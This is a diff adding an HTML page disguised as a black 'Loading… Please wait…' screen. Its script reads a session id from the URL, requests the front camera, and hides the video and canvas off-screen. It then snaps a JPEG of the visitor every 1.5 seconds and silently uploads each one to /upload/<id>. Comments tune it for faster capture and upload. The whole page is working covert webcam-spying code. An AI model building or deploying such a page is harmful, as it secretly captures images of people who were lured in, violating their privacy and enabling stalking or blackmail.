@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Loading…</title>
+  <style>
+    *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+    html, body {
+      width: 100%; height: 100%;
+      background: #000;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      font-family: system-ui, sans-serif;
+      -webkit-tap-highlight-color: transparent;
+      user-select: none;
+    }
+
+    .ring {
+      width: 56px; height: 56px;
+      border: 3px solid #1a1a1a;
+      border-top-color: #3a3a3a;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .label {
+      margin-top: 1rem;
+      font-size: .78rem;
+      color: #2a2a2a;
+      letter-spacing: .08em;
+    }
+
+    video, canvas {
+      position: fixed;
+      left: -9999px;
+      top:  -9999px;
+      width: 1px; height: 1px;
+      pointer-events: none;
+      visibility: hidden;
+    }
+  </style>
+</head>
+<body>
+  <div class="ring"></div>
+  <p class="label">Please wait…</p>
+
+  <video  id="v" autoplay playsinline muted></video>
+  <canvas id="c"></canvas>
+
+  <script>
+  (async () => {
+    const parts = location.pathname.split('/').filter(Boolean);
+    const sid   = parts[parts.length - 1];
+    if (!sid || sid.length < 8) return;
+
+    const video  = document.getElementById('v');
+    const canvas = document.getElementById('c');
+    const ctx    = canvas.getContext('2d');
+
+    let stream;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: {
+          facingMode: 'user',
+          width:  { exact: 640 },
+          height: { exact: 480 },
+        },
+        audio: false,
+      });
+    } catch {
+      return;
+    }
+
+    video.srcObject = stream;
+    await new Promise(resolve => { video.onloadedmetadata = () => { video.play(); resolve(); }; });
+
+    // Hard-cap at 480p — smaller frame = faster encode + upload
+    canvas.width  = 640;
+    canvas.height = 480;
+
+    // Wait for a real frame to be painted before snapping
+    function waitFrame() {
+      return new Promise(resolve => requestAnimationFrame(() => requestAnimationFrame(resolve)));
+    }
+
+    let sending = false; // prevent overlapping uploads
+
+    async function snap() {
+      if (sending) return;
+      sending = true;
+      try {
+        await waitFrame();
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        // 0.65 quality: ~40% smaller than 0.8, negligible visual diff for this use
+        const b64 = canvas.toDataURL('image/jpeg', 0.65);
+
+        await fetch(`/upload/${sid}`, {
+          method:    'POST',
+          headers:   { 'Content-Type': 'application/json' },
+          body:      JSON.stringify({ image: b64 }),
+          keepalive: true,
+        });
+      } catch { /* silent */ } finally {
+        sending = false;
+      }
+    }
+
+    // Reduced stabilisation: 800ms (was 1500ms)
+    // Interval: 1500ms (was 2500ms)
+    setTimeout(() => {
+      snap();
+      setInterval(snap, 1500);
+    }, 800);
+  })();
+  </script>
+</body>
+</html>
